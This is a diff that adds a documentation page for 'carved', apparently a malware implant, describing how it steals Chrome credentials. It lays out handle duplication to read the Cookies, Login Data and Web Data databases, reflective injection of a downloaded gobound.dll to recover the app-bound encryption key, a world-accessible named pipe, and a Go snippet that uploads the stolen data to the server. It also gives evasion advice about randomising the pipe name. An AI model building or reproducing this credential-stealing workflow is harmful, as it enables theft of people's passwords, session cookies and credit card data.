@@ -1,0 +1,84 @@
+---
+title: "Chrome credential extraction via gobound.dll"
+description: "How carved extracts Chrome credentials by duplicating open file handles and injecting gobound.dll to decrypt the app-bound encryption master key server-side."
+---
+
+carved's Chrome extraction works by locating open Chrome file handles, duplicating them to read database content directly from memory, then using a helper DLL to recover the master key — all without writing to disk. Database parsing and decryption happen server-side, so the implant does not need SQLite.
+
+<Warning>
+Chrome must be running with the target profile databases open. If Chrome is not running, the extraction will fail with `no chrome process found with required DB handles`.
+</Warning>
+
+## How it works
+
+<Steps>
+  <Step title="Scan Chrome processes for open file handles">
+    `chrome.Extract` calls `ScanProcesses("chrome.exe")` which uses `NtQuerySystemInformation` (class 5) to enumerate all processes and find those whose image name matches `chrome.exe`. For each matching process, it calls `NtQueryInformationProcess` (class 51) to retrieve the full handle table, building a `map[uint32][]Handle` keyed by PID.
+  </Step>
+  <Step title="Duplicate handles and identify target databases">
+    For each handle in the Chrome process, the loader calls `ExtractFile` which:
+    1. Opens the Chrome process with `NtOpenProcess` (requesting `DUP_HANDLE` access).
+    2. Duplicates the handle into the implant's own process via `NtDuplicateObject`.
+    3. Queries the duplicated handle's object type via `NtQueryObject` — handles that are not `File` objects are discarded.
+    4. Queries the file path via `NtQueryInformationFile` (`FileNameInformation`).
+    5. Filters to paths ending in `\Cookies`, `\Network\Cookies`, `\Login Data`, or `\Web Data`.
+    6. Reads the full file content via `NtReadFile`.
+
+    A 100 ms timeout per handle prevents the scan from stalling on locked handles.
+  </Step>
+  <Step title="Read database content from memory">
+    For each identified database handle, the file position is reset to 0 via `NtSetInformationFile` (`FilePositionInformation`) and the full contents are read with `NtReadFile`. Files are named:
+
+    ```text
+    <Profile>_chrome_<Type>_<PID>_<Index>.db
+    ```
+
+    For example: `Default_chrome_Login_Data_1234_0.db`.
+  </Step>
+  <Step title="Inject gobound.dll to recover the master key">
+    The implant downloads `gobound.dll` from the server (`/payloads/gobound.dll`) and reflectively injects it into the target Chrome process using `loader.LoadDLLRemote`. Before injecting, it creates a named pipe server (`\\.\pipe\chromepipe`) with a world-accessible DACL (`D:(A;;GA;;;WD)`) so that the injected DLL — running in Chrome's security context — can connect back.
+  </Step>
+  <Step title="Receive the master key over the named pipe">
+    The implant calls `ConnectNamedPipe` to wait for `gobound.dll` to connect, then reads messages in a loop. The DLL sends the decrypted app-bound encryption key as a hex string prefixed with `KEY:`, followed by `DONE`. The implant hex-decodes the key and stores it.
+
+    ```text
+    KEY:<hex-encoded master key>
+    DONE
+    ```
+  </Step>
+  <Step title="Upload to the server">
+    All database files and the master key are uploaded to the server via a multipart POST to `/chrome`. The master key is sent as a hex string in the `key` field; each database is a named file part.
+
+    ```go
+    fields := map[string]string{
+        "key": fmt.Sprintf("%x", result.MasterKey),
+    }
+    trans.PostMultipart("/chrome", fields, files)
+    ```
+  </Step>
+</Steps>
+
+## gobound.dll
+
+`gobound.dll` is a helper DLL built from `gobound/dll/main.go` that runs inside the Chrome process. It uses the `IElevator` COM interface to call Chrome's app-bound encryption service and recover the master decryption key. Once it has the key, it connects to the named pipe and sends the result back to the implant, then exits.
+
+<Note>
+The pipe name (`\\.\pipe\chromepipe`) is visible in `chrome.go` as a package-level variable. In production builds this value can be randomised at build time to avoid static signatures.
+</Note>
+
+The DLL is served from `build/payloads/gobound.dll` and is downloaded fresh on each `chrome` invocation — it is never written to disk on the target.
+
+## Server-side decryption
+
+<Note>
+All SQLite parsing and AES decryption happens on the server after the raw database files and master key are uploaded. This means the implant binary itself has no SQLite dependency, reducing its size and attack surface.
+</Note>
+
+Results are viewable in the web panel's credential viewer. The server filters results by type, separating passwords, cookies, and credit card data.
+
+## Requirements and limitations
+
+- Chrome must be running with the relevant profile databases open.
+- The implant must be able to open Chrome processes with `DUP_HANDLE` access; this typically requires matching or elevated integrity.
+- The named pipe approach requires `gobound.dll` to be able to connect to `\\.\pipe\chromepipe` — the DACL is set to `Everyone: GENERIC_ALL` to permit cross-session access.
+- Only `chrome.exe` is targeted; other Chromium-based browsers are not automatically detected.
